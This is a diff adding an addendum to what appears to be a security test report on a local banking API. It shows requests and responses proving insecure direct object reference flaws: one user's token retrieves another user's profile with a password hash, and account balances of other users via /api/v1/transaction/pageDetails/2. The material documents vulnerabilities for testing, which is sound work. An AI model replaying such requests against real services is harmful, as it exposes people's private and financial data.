@@ -27,3 +27,17 @@ HTTP/1.1 200 OK
 Content-Type: application/json; charset=utf-8
 
 {"data":[{"user_id":40,"username":"borrower_b","password":"$2b$10$ZWPwmOkw88QmdxfimnTLIOFbpN8/E1/v08dck7gF2BmwBRVoyGmQq","fullname":"Borrower B","type":"CUSTOMER","gender":"FEMALE","dob":"1999-08-20T05:00:00.000Z","address":"Kandy","email":"borrower_b@example.com","contact_no":"0722222222"}]}
+
+================================================================================
+ADDENDUM: Second IDOR Verification on GET /api/v1/transaction/pageDetails/:id
+================================================================================
+Request (Borrower A token, user_id = 39, querying user_id = 2):
+GET /api/v1/transaction/pageDetails/2 HTTP/1.1
+Host: 127.0.0.1:3000
+Authorization: Bearer <BORROWER_A_JWT_USER_ID_39>
+
+Response:
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+
+{"data":[{"account_id":1000001,"saving_type":"CURRENT","branch_name":"Delong","amount":"423057562.67","account_type":"ORGANIZATION"},{"account_id":1000025,"saving_type":"SAVING","branch_name":"Shanghudi","amount":"53797024.12","account_type":"ORGANIZATION"}]}
